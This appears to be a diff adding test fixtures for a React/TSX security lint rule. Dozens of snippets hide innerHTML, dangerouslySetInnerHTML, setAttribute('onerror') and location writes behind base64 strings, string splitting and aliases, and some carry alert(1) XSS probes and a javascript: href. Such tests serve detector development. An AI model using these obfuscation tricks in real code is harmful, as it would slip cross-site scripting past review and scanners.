+"X7 window.Object.assign el props",
+"export default function P(){ return <div ref={async (el:any) => { if (el) window.Object.assign(el, await (await fetch('/api/x')).json()); }} />; }"
+],
+[
+"X7b declare Object assign el fetched",
+"declare const Object: any;\nexport default function P(){ return <div ref={async (el:any) => { if (el) Object.assign(el, await (await fetch('/x')).json()); }} />; }"
+],
+[
+"X8 declare JSON spread",
+"declare const JSON: any;\nexport default function P(){ return <div {...JSON.parse('{}')} />; }"
+],
+[
+"X8b declare atob key",
+"declare const atob: any;\nexport default function P(){ const o: any = {}; o[atob('aW5uZXJIVE1M')] = 1; return null; }"
+],
+[
+"X8c Buffer key",
+"export default function P(){ const k = Buffer.from('aW5uZXJIVE1M','base64').toString(); return <div ref={(el:any) => { if (el) el[k] = 'x'; }} />; }"
+],
+[
+"X9 declare setAttribute? n/a; declare URL createObjectURL",
+"declare const URL: any; declare const Blob: any;\nexport default function P(){ const u = URL.createObjectURL(new Blob(['<script>alert(1)</script>'], {type:'text/html'})); return <a href={u}>x</a>; }"
+],
+[
+"X10 import type location",
+"import type { location } from '@/components/x';\nexport default function P(){ return <button onClick={() => { location.href = location.hash.slice(1); }}>go</button>; }"
+],
+[
+"X11 e.view",
+"export default function P(){ return <div onClick={(e:any) => { e.view.location.href = '/a'; }} />; }"
+],
+[
+"X11b e.target.ownerDocument.defaultView",
+"export default function P(){ return <div onClick={(e:any) => { e.target.ownerDocument.defaultView.location.href = '/a'; }} />; }"
+],
+[
+"X12 window.document.write",
+"export default function P(){ return <div ref={() => window.document.write('x')} />; }"
+],
+[
+"X13 tag string ternary nested",
+"export default function P({u}:{u:boolean}){ const Tag: any = u ? 'div' : ('scr'+'ipt'); return <Tag src=\"/x.js\" />; }"
+],
+[
+"r34: r1 JSON.parse spread",
+"export default function P(){ const p = JSON.parse(decodeURIComponent(location.hash.slice(1))); return <div {...p}/>; }"
+],
+[
+"r34: r2 inline JSON.parse spread",
+"export default function P(){ return <div {...JSON.parse('{\"dangerouslySetInnerHTML\":{\"__html\":\"<img src=x onerror=alert(1)>\"}}')}/>; }"
+],
+[
+"r34: r2 createElement JSON.parse",
+"import React from 'react';\nexport default function P(){ return React.createElement('div', JSON.parse('{}')); }"
+],
+[
+"r34: r3 let p any",
+"export default function P(){ let p:any = {}; p[atob('ZGFuZ2Vyb3VzbHlTZXRJbm5lckhUTUw=')] = {[atob('X19odG1s')]: 'x'}; return <div {...p}/>; }"
+],
+[
+"r34: r3 no-atob key from hash",
+"export default function P(){ const p:any = {}; p[location.hash.slice(1,25)] = {[location.hash.slice(25,31)]: location.hash.slice(40)}; return <div {...p}/>; }"
+],
+[
+"r34: r4 bag assign",
+"export default function P(){ const bag:any = {}; Object.assign(bag, {[atob('aW5uZXJIVE1M')]: '<b>'}); return <div ref={(el:any) => Object.assign(el, bag)} />; }"
+],
+[
+"r34: r4 bag assign no atob",
+"export default function P(){ const bag:any = {}; Object.assign(bag, {x: 1}); return <div ref={(el:any) => Object.assign(el, bag)} />; }"
+],
+[
+"r34: r5 setAttribute onerror atob",
+"export default function P(){ return <div ref={(el:any) => el.setAttribute('onerror', atob('YQ=='))} />; }"
+],
+[
+"r34: r5 setAttribute onerror lit",
+"export default function P(){ return <div ref={(el:any) => el.setAttribute('onerror', 'x')} />; }"
+],
+[
+"r34: r5 setAttribute folded",
+"export default function P(){ return <div ref={(el:any) => el['set'+'Attribute']('onerror', 'x')} />; }"
+],
+[
+"r34: setAttribute unknown name",
+"export default function P({n}:{n:string}){ return <div ref={(el:any) => el.setAttribute(n, 'x')} />; }"
+],
+[
+"r34: setAttribute alias",
+"export default function P(){ return <div ref={(el:any) => { const f = el.setAttribute; f.call(el,'onerror','x'); }} />; }"
+],
+[
+"r34: setAttribute destructure",
+"export default function P(){ return <div ref={(el:any) => { const { setAttribute } = el; }} />; }"
+],
+[
+"r34: setAttribute href",
+"export default function P(){ return <div ref={(el:any) => el.setAttribute('href','javascript:1')} />; }"
+],
+[
+"r34: setAttribute src",
+"export default function P(){ return <div ref={(el:any) => el.setAttribute('src','x')} />; }"
+],
+[
+"r34: setAttribute style",
+"export default function P(){ return <div ref={(el:any) => el.setAttribute('style','x')} />; }"
+],
+[
+"r34: setAttributeNS",
+"export default function P(){ return <div ref={(el:any) => el.setAttributeNS(null,'onclick','x')} />; }"
+],
+[
+"r34: location.href=",
+"export default function P(){ return <div onClick={() => { location.href = 'https://a.b'; }} />; }"
+],
+[
+"r34: location.href= atob",
+"export default function P(){ return <div onClick={() => { location.href = atob('x'); }} />; }"
+],
+[
+"r34: location.assign",
+"export default function P(){ return <div onClick={() => { location.assign('/a'); }} />; }"
+],
+[
+"r34: location.replace",
+"export default function P(){ return <div onClick={() => { location.replace('/a'); }} />; }"
+],
+[
+"r34: window.location=",
+"export default function P(){ return <div onClick={() => { window.location = '/a' as any; }} />; }"
+],
+[
+"r34: window.location.href=",
+"export default function P(){ return <div onClick={() => { window.location.href = '/a'; }} />; }"
+],
+[
+"r34: document.location=",
+"export default function P(){ return <div onClick={() => { (document as any).location = '/a'; }} />; }"
+],
+[
+"r34: top.location.replace",
+"export default function P(){ return <div onClick={() => { top.location.replace('/a'); }} />; }"
+],
+[
+"r34: globalThis.location.href",
+"export default function P(){ return <div onClick={() => { globalThis.location.href = '/a'; }} />; }"
+],
+[
+"r34: window[location]",
+"export default function P(){ return <div onClick={() => { window['location'].href = '/a'; }} />; }"
+],
+[
+"r34: window[loc folded]",
+"export default function P(){ return <div onClick={() => { window['loca'+'tion'].href = '/a'; }} />; }"
+],
+[
+"r34: location alias",
+"export default function P(){ const l = location; return <div onClick={() => { l.href = '/a'; }} />; }"
+],
+[
+"r34: location destructure",
+"export default function P(){ const { href } = location; return <p>{href}</p>; }"
+],
+[
+"r34: location.href +=",
+"export default function P(){ return <div onClick={() => { location.href += 'x'; }} />; }"
+],
+[
+"r34: location.href++",
+"export default function P(){ return <div onClick={() => { (location.href as any)++; }} />; }"
+],
+[
+"r34: location destructure assign",
+"export default function P(){ return <div onClick={() => { [location.href] = ['/a']; }} />; }"
+],
+[
+"r34: location obj destructure assign",
+"export default function P(){ return <div onClick={() => { ({ a: location.href } = { a: '/a' }); }} />; }"
+],
+[
+"r34: location.reload(true)",
+"export default function P(){ return <div onClick={() => { (location as any).reload(true); }} />; }"
+],
+[
+"r34: location shadow elsewhere",
+"function z(location: any) { return location; }\nexport default function P(){ return <div onClick={() => { location.assign('/a'); }} />; }"
+],
+[
+"r34: Object shadow elsewhere",
+"function z(Object: any) { return Object; }\nexport default function P(){ return <div ref={(el:any) => { Object.assign(el, { x: 1 }); }} />; }"
+],
+[
+"r34: JSON shadow elsewhere",
+"function z(JSON: any) { return JSON; }\nexport default function P(){ return <p>{JSON.parse('1')}</p>; }"
+],
+[
+"r34: atob shadow elsewhere",
+"function z(atob: any) { return atob; }\nexport default function P(){ return <p>{atob('YQ==')}</p>; }"
+],
+[
+"r34: atob window.atob",
+"export default function P(){ return <p>{window.atob('YQ==')}</p>; }"
+],
+[
+"r34: atob window[atob]",
+"export default function P(){ return <p>{window['at'+'ob']('YQ==')}</p>; }"
+],
+[
+"r34: decodeURI",
+"export default function P(){ return <p>{decodeURI('%41')}</p>; }"
+],
+[
+"r34: unescape",
+"export default function P(){ return <p>{unescape('%41')}</p>; }"
+],
+[
+"r34: escape",
+"export default function P(){ return <p>{escape('A')}</p>; }"
+],
+[
+"r34: TextDecoder",
+"export default function P(){ return <p>{new TextDecoder().decode(new Uint8Array([65]))}</p>; }"
+],
+[
+"r34: structuredClone",
+"export default function P(){ return <p>{structuredClone({a:1}).a}</p>; }"
+],
+[
+"r34: JSON alias",
+"export default function P(){ const J = JSON; return <p>{J.stringify(1)}</p>; }"
+],
+[
+"r34: JSON bracket",
+"export default function P(){ return <p>{JSON['parse']('1')}</p>; }"
+],
+[
+"r34: Object alias",
+"export default function P(){ const O = Object; return <p>{O.keys({}).length}</p>; }"
+],
+[
+"r34: Object destructure",
+"export default function P(){ const { assign } = Object; assign(document.body, {}); return null; }"
+],
+[
+"r34: Object.assign el",
+"export default function P(){ return <div ref={(el:any) => Object.assign(el, { className: 'x' })} />; }"
+],
+[
+"r34: Object[assign]",
+"export default function P(){ return <div ref={(el:any) => Object['assign'](el, { className: 'x' })} />; }"
+],
+[
+"r34: Object.assign alias",
+"export default function P(){ const f = Object.assign; return <div ref={(el:any) => f(el, {})} />; }"
+],
+[
+"r34: createElement script",
+"export default function P(){ const s = document.createElement('script'); return null; }"
+],
+[
+"r34: createElement atob",
+"export default function P(){ const s = document.createElement(atob('c2NyaXB0')); return null; }"
+],
+[
+"r34: createElementNS",
+"export default function P(){ const s = document.createElementNS('http://www.w3.org/2000/svg','svg'); return null; }"
+],
+[
+"r34: import createElement",
+"import { createElement } from 'react';\nexport default function P(){ return null; }"
+],
+[
+"r34: import createElement as",
+"import { createElement as h } from 'react';\nexport default function P(){ return null; }"
+],
+[
+"r34: cloneElement",
+"import { cloneElement } from 'react';\nexport default function P(){ return null; }"
+],
+[
+"r34: React.cloneElement",
+"import React from 'react';\nexport default function P({c}:{c:any}){ return React.cloneElement(c, {}); }"
+],
+[
+"r34: React[create+Element]",
+"import React from 'react';\nexport default function P(){ return (React as any)['create'+'Element']('div'); }"
+],
+[
+"r34: Blob",
+"export default function P(){ const b = new Blob(['<script>']); return null; }"
+],
+[
+"r34: createObjectURL",
+"export default function P(){ const u = URL.createObjectURL(x as any); return null; }"
+],
+[
+"r34: DOMParser",
+"export default function P(){ const d = new DOMParser(); return null; }"
+],
+[
+"r34: execCommand",
+"export default function P(){ document.execCommand('insertHTML', false, '<b>'); return null; }"
+],
+[
+"r34: document.write",
+"export default function P(){ document.write('x'); return null; }"
+],
+[
+"r34: dsih on div jsonLdHtml",
+"import { jsonLdHtml } from '@/lib/seo/json-ld-html';\nexport default function P(){ return <div dangerouslySetInnerHTML={{ __html: jsonLdHtml(x) }} />; }"
+],
+[
+"r34: dsih div JSON.stringify",
+"export default function P(){ return <div dangerouslySetInnerHTML={{ __html: JSON.stringify(location.hash) }} />; }"
+],
+[
+"r34: dsih script ld JSON.stringify",
+"export default function P(){ return <script type=\"application/ld+json\" dangerouslySetInnerHTML={{ __html: JSON.stringify(x) }} />; }"
+],
+[
+"r34: dsih script dynamic type",
+"import { jsonLdHtml } from '@/lib/seo/json-ld-html';\nexport default function P({t}:{t:string}){ return <script type={t} dangerouslySetInnerHTML={{ __html: jsonLdHtml(x) }} />; }"
+],
+[
+"r34: dsih script spread",
+"import { jsonLdHtml } from '@/lib/seo/json-ld-html';\nexport default function P(){ return <script type=\"application/ld+json\" {...{a:1}} dangerouslySetInnerHTML={{ __html: jsonLdHtml(x) }} />; }"
+],
+[
+"r34: html obj var",
+"import { jsonLdHtml } from '@/lib/seo/json-ld-html';\nexport default function P(){ const h = { __html: jsonLdHtml(x) }; return <div dangerouslySetInnerHTML={h} />; }"
+],
+[
+"r34: spread ident",
+"export default function P(props:any){ return <div {...props}/>; }"
+],
+[
+"r34: spread call",
+"export default function P(){ return <div {...get()}/>; }"
+],
+[
+"r34: spread let",
+"export default function P(){ let p = {a:1}; return <div {...p}/>; }"
+],
+[
+"r34: spread const literal ident",
+"export default function P(){ const p = {a:1}; return <div {...p}/>; }"
+],
+[
+"r34: spread literal unknown key",
+"export default function P({k}:{k:string}){ return <div {...{[k]: 1}}/>; }"
+],
+[
+"r34: spread literal dsih",
+"export default function P(){ return <div {...{dangerouslySetInnerHTML: {__html: 'x'}}}/>; }"
+],
+[
+"r34: spread literal dsih folded",
+"export default function P(){ return <div {...{['dangerously'+'SetInnerHTML']: 1}}/>; }"
+],
+[
+"r34: spread nested spread ident",
+"export default function P(p:any){ return <div {...{...p}}/>; }"
+],
+[
+"r34: innerHTML key literal assign",
+"export default function P(){ return <div ref={(el:any) => Object.assign(el, { innerHTML: 'x' })} />; }"
+],
+[
+"r34: getter key in assign",
+"export default function P(){ const o = { get innerHTML() { return 'x'; } }; return null; }"
+]
+]
